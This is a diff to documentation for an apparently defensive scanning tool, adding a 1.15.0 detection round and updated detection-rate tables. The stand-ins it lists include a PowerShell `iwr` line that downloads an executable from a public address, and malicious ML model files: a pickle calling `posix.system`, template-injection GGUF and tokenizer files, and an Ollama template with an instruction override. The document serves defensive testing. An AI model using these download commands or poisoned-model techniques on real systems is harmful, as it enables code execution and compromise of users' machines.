@@ -210,7 +210,7 @@ The same 14 stand-ins, run as root in a throwaway container (Ubuntu 24.04) with 
 
 The count reads the lines the module already collects, so it needs no extra privilege and no extra time. The threshold of ten is a starting point: a service account with a stale password can reach it without any attack.
 
-## Where the measured rates stand (1.14.0)
+## Where the measured rates stand (1.15.0)
 
 False negatives are counted against planted stand-ins; false positives are counted against hosts where nothing was planted. Both are small numbers from a handful of hosts, not rates for the world, and each row says what was and was not re-measured.
 
@@ -219,7 +219,8 @@ False negatives are counted against planted stand-ins; false positives are count
 | Linux, first round (1.10.0) | 14 | 7 | 5 | 2 | Disposable container, root |
 | Linux, now (1.12.0) | 14 | 13 of the 13 that could be planted | 0 | 1 not planted (no `crontab` command in the container) | Same kind of container, Ubuntu 24.04, root |
 | Windows, first round (1.10.0) | 29 | 20 | 6 | 3 | Windows Sandbox, administrator |
-| Windows, now (1.14.0) | 29 | 23 | 4 | 2 not reproducible in the Sandbox (no 4625 offline, Defender not running) | Windows Sandbox, administrator; see the re-measured round below |
+| Windows, 1.14.0 | 29 | 23 | 4 | 2 not reproducible in the Sandbox (no 4625 offline, Defender not running) | Windows Sandbox, administrator; see the re-measured round below |
+| Windows, now (1.15.0) | 39 (the 29, W29 to W33 for 1.13 and 1.14, W34 to W38 for 1.15) | 33 | 4 | 2 not reproducible, as above | Windows Sandbox, administrator; see the 1.15.0 round below |
 
 | Host where nothing was planted | Findings | Judged |
 |---|---|---|
@@ -429,6 +430,45 @@ reported only, W21 (extra share) is reported only, W23 (failed logons) cannot be
 | W33 | T1027 | Sleeping PowerShell whose command line holds a base64 `https://` | Finding (process) |
 
 The run took 26 seconds with `-All` and raised 34 findings, every one traceable to a stand-in.
+
+## Detection round (1.15.0)
+
+The same injection script in Windows Sandbox (offline, administrator), with five stand-ins for the
+three checks added in 1.15.0. Nothing was run: the history line was written, not typed; the
+sleeping PowerShell only holds the URL; the binary, the pickle and the GGUF file are a few bytes
+written to Downloads.
+
+| ID | Technique | Stand-in | Result |
+|---|---|---|---|
+| W34 | T1105 | PowerShell history line `iwr http://<public address>:8080/a.exe` | Finding (process) |
+| W35 | T1105 | Sleeping PowerShell whose command line holds a URL to a public address on port 9000 | Finding (process) |
+| W36 | T1204.002 | A file in Downloads that starts with `MZ` and carries no signature | Finding (indicators, unsigned-binary) |
+| W37 | T1195 | A protocol-4 pickle in Downloads whose STACK_GLOBAL calls `posix.system` | Finding (indicators, ml-model, High) |
+| W38 | T1195 | A GGUF file in Downloads whose `tokenizer.chat_template` reaches `__init__.__globals__` | Finding (indicators, ml-model, High) |
+
+The earlier stand-ins came out as in the 1.14.0 round: W03, W18 and W21 reported only, W20
+reported only (by design), W23 and W28 not reproducible in the Sandbox. The run took 35 seconds
+with `-All`. The signature check read four binaries in the Sandbox's user folders and temp, and
+one was unsigned (W36); the model check read two files, both stand-ins.
+
+On the developer workstation (not elevated, `indicators` alone, two runs each), the module took
+10.3 and 10.7 seconds before and 13.6 and 13.7 seconds after. The first draft walked Downloads,
+Desktop and temp a second time with `Get-ChildItem`, and a run of that module took 37 seconds end to end; it now walks the user
+folders once with `DirectoryInfo` (4.7 s against 16 s for 127,000 files), three levels deep and
+without build folders, and reuses the temp walk the module already made. Without those limits
+the check named 134 of the developer's own unsigned build outputs on the Desktop; with them it
+named one, the test file planted for it.
+
+A full `-All` run on the same workstation, two runs each: 70 seconds and a peak working set of
+414 to 416 MB before, 73 seconds and 428 to 432 MB after. The first draft read a GGUF or pickle
+file whole and failed the 500 MB budget of `Test-Security.ps1` (N2) at 561 MB; model files are now
+read in 1 MB windows through one reused buffer.
+
+On a disposable Linux VM, not root, four model stand-ins were planted in the user's Downloads and
+caches: a PyTorch-style pickle calling `posix.system`, a GGUF file whose template reaches
+`__init__.__globals__`, a Hugging Face `tokenizer_config.json` reaching `__class__`, and an Ollama
+template blob with an instruction override. All four became findings (three High, one Review),
+and the module read nothing else.
 
 ### `-Quick` on a workstation (1.14.0)
 
